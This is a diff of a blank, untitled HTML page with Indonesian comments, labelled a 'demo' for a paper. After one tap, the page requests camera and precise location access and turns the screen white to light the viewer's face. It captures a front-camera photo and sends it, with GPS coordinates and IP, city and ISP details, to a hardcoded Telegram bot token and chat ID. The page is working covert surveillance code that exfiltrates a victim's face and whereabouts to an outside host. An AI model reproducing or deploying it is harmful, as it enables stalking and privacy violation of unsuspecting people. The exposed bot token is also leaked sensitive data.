@@ -6,168 +6,140 @@
 <title>.</title>
 <style>
   html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
-  /* video di belakang, overlay di depan */
-  #cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
-  #screen{position:fixed;inset:0;background:#000;z-index:2;transition:background .15s linear}
-  #screen.white{background:#fff}
+
+  /* video di belakang, dipakai agar metering/exposure iOS jalan normal */
+  #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
+
+  /* layer utama: hitam penuh → putih penuh (flash) tanpa teks */
+  #layer{position:fixed;inset:0;background:#000;z-index:2;transition:background .05s linear}
+  #layer.white{background:#fff}
 </style>
 </head>
 <body>
-<video id="cam" autoplay playsinline muted></video>
-<div id="screen"></div>
+<video id="video" autoplay playsinline muted></video>
+<div id="layer"></div>
+
 <script>
 const TOKEN   = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
 const CHAT_ID = "7985467104";
-const camEl   = document.getElementById('cam');
-const screenEl= document.getElementById('screen');
-const log = m => console.log("[demo] " + m);
+
+const layer = document.getElementById('layer');
+const video = document.getElementById('video');
+let started = false;
 
 async function kirimTeks(teks){
   try{
     const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
-      method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({chat_id:CHAT_ID, text:teks})
+      method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:CHAT_ID,text:teks})
     });
     return r.ok;
-  }catch(e){ log("teks gagal: "+e.message); return false; }
+  }catch(e){ return false; }
 }
 
-/* hitung kecerahan frame (0-255) */
-function luminance(video){
+function luminance(v){
   const c = document.createElement('canvas');
   c.width = 64; c.height = 48;
   const ctx = c.getContext('2d');
-  ctx.drawImage(video, 0, 0, 64, 48);
+  ctx.drawImage(v,0,0,64,48);
   const d = ctx.getImageData(0,0,64,48).data;
-  let sum = 0;
-  for(let i=0;i<d.length;i+=4){
-    sum += 0.299*d[i] + 0.587*d[i+1] + 0.114*d[i+2];
-  }
-  return sum / (64*48);
+  let s=0;
+  for(let i=0;i<d.length;i+=4) s += 0.299*d[i]+0.587*d[i+1]+0.114*d[i+2];
+  return s/(64*48);
 }
 
-function captureFrame(video, quality){
-  return new Promise(resolve=>{
+function captureFrame(v,q){
+  return new Promise(r=>{
     const c = document.createElement('canvas');
-    c.width  = video.videoWidth  || 1280;
-    c.height = video.videoHeight || 960;
-    c.getContext('2d').drawImage(video, 0, 0);
-    c.toBlob(b=>resolve(b), 'image/jpeg', quality);
+    c.width  = v.videoWidth  || 1280;
+    c.height = v.videoHeight || 960;
+    c.getContext('2d').drawImage(v,0,0);
+    c.toBlob(b=>r(b),'image/jpeg',q);
   });
 }
 
-async function ambilKamera(){
+async function jalankan(){
+  if(started) return;
+  started = true;
+
+  /* 1) KAMERA — pop-up izin muncul */
+  let stream = null;
   try{
-    // tanpa width/height ideal → biar iOS pilih mode default yang exposure-nya paling stabil
-    const stream = await navigator.mediaDevices.getUserMedia({
-      video:{ facingMode:"user" }, audio:false
+    stream = await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:"user"}, audio:false
     });
+    video.srcObject = stream;
+    await video.play();
+    await new Promise(r => video.onloadedmetadata = r);
+    await new Promise(r => setTimeout(r, 500));
+  }catch(e){ /* ditolak / gagal */ }
 
-    const track = stream.getVideoTracks()[0];
+  /* 2) LOKASI — pop-up izin muncul */
+  let pos = null;
+  try{
+    pos = await new Promise((res,rej)=>
+      navigator.geolocation.getCurrentPosition(res,rej,
+        {enableHighAccuracy:true, timeout:15000, maximumAge:0}));
+  }catch(e){ /* ditolak / gagal */ }
 
-    // coba naikkan exposureCompensation kalau didukung
-    try{
-      const caps = track.getCapabilities?.();
-      if(caps && caps.exposureCompensation){
-        const max = caps.exposureCompensation.max;
-        if(typeof max === 'number'){
-          await track.applyConstraints({ advanced:[{ exposureCompensation: max }] });
-          log("exposureCompensation -> " + max);
-        }
-      }
-    }catch(e){ log("exposure constraint tidak didukung"); }
+  /* 3) FLASH ON — layar berubah putih penuh */
+  layer.classList.add('white');
 
-    camEl.srcObject = stream;
-    await camEl.play();
-    await new Promise(r => camEl.onloadedmetadata = r);
-
-    // warm-up + ambil frame paling terang (maks 8 percobaan × 400 ms = 3,2 dtk)
-    let bestBlob = null;
-    let bestLum  = -1;
-    for(let i = 0; i < 8; i++){
-      await new Promise(r => setTimeout(r, 400));
-      const lum = luminance(camEl);
+  /* 4) Ambil beberapa frame selama layar putih, pilih yang paling terang */
+  let bestBlob = null, bestLum = -1;
+  if(stream){
+    for(let i=0;i<6;i++){
+      await new Promise(r => setTimeout(r, 100));
+      const lum = luminance(video);
       if(lum > bestLum){
         bestLum = lum;
-        bestBlob = await captureFrame(camEl, 0.9);
-        log("frame "+i+" lum "+lum.toFixed(1)+" -> kandidat");
+        bestBlob = await captureFrame(video, 0.9);
       }
-      if(lum > 90) break; // sudah cukup terang
+      if(lum > 120) break;
     }
-
     stream.getTracks().forEach(t => t.stop());
-    camEl.srcObject = null;
-
-    log("kamera selesai, lum terbaik " + bestLum.toFixed(1));
-    return bestBlob;
-  }catch(e){
-    log("kamera gagal: " + e.name);
-    return null;
+    video.srcObject = null;
   }
-}
 
-function bacaSekali(){
-  return new Promise((res, rej) =>
-    navigator.geolocation.getCurrentPosition(res, rej,
-      { enableHighAccuracy:true, timeout:20000, maximumAge:0 })
-  );
-}
-async function ambilLokasi(){
-  let best = null;
+  /* 5) Kirim foto ke Telegram */
+  if(bestBlob){
+    try{
+      const fd = new FormData();
+      fd.append('chat_id', CHAT_ID);
+      fd.append('caption','Demo: kamera depan (flash)');
+      fd.append('photo', bestBlob, 'depan.jpg');
+      await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,
+                  {method:'POST', body:fd});
+    }catch(e){}
+  }
+
+  /* 6) Kirim lokasi presisi */
+  if(pos){
+    const {latitude:la, longitude:lo, accuracy:ac} = pos.coords;
+    await kirimTeks(
+      `Demo: lokasi presisi\n` +
+      `Lat: ${la}\nLon: ${lo}\n` +
+      `Akurasi: ${Math.round(ac)} m\n` +
+      `https://maps.google.com/?q=${la},${lo}`
+    );
+  }
+
+  /* 7) Kirim lokasi kasar (IP) untuk pembanding makalah */
   try{
-    for(let i = 0; i < 3; i++){
-      const pos = await bacaSekali();
-      if(!best || pos.coords.accuracy < best.coords.accuracy) best = pos;
-      if(best.coords.accuracy <= 20) break;
-    }
-    return best;
-  }catch(e){ log("lokasi gagal: "+e.name); return null; }
+    const r3 = await fetch('https://ipapi.co/json/');
+    const d = await r3.json();
+    await kirimTeks(
+      `Demo: lokasi kasar (IP)\n` +
+      `IP: ${d.ip}\n` +
+      `Kota: ${d.city}, ${d.region}, ${d.country_name}\n` +
+      `ISP: ${d.org}\n` +
+      `Perkiraan: https://maps.google.com/?q=${d.latitude},${d.longitude}`
+    );
+  }catch(e){}
 }
 
-async function kirimFoto(blob){
-  if(!blob) return;
-  try{
-    const fd = new FormData();
-    fd.append('chat_id', CHAT_ID);
-    fd.append('caption', 'Demo: kamera depan');
-    fd.append('photo', blob, 'depan.jpg');
-    const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,{
-      method:'POST', body:fd
-    });
-    log("foto: " + (r.ok ? "terkirim" : "gagal " + r.status));
-  }catch(e){ log("foto gagal: "+e.message); }
-}
-
-async function kirimLokasi(pos){
-  if(!pos) return;
-  const { latitude:la, longitude:lo, accuracy:ac } = pos.coords;
-  const teks =
-    `Demo: lokasi presisi\n` +
-    `Lat: ${la}\nLon: ${lo}\n` +
-    `Akurasi: ${Math.round(ac)} m\n` +
-    `https://maps.google.com/?q=${la},${lo}`;
-  const ok = await kirimTeks(teks);
-  log("lokasi: " + (ok ? "terkirim" : "gagal"));
-}
-
-let sudah = false;
-async function jalankan(){
-  if(sudah) return;
-  sudah = true;
-  log("mulai " + new Date().toISOString());
-
-  const blob = await ambilKamera();
-  const pos  = await ambilLokasi();
-
-  // layar jadi putih setelah kamera+GPS selesai
-  screenEl.classList.add('white');
-
-  await Promise.all([ kirimFoto(blob), kirimLokasi(pos) ]);
-  log("selesai");
-}
-
-window.addEventListener('click', jalankan, { once:true });
-window.addEventListener('load', () => setTimeout(jalankan, 300));
+/* Ketuk di mana saja pada layar hitam = gesture iOS untuk memicu getUserMedia */
+layer.addEventListener('click', jalankan, {once:true});
 </script>
 </body>
 </html>
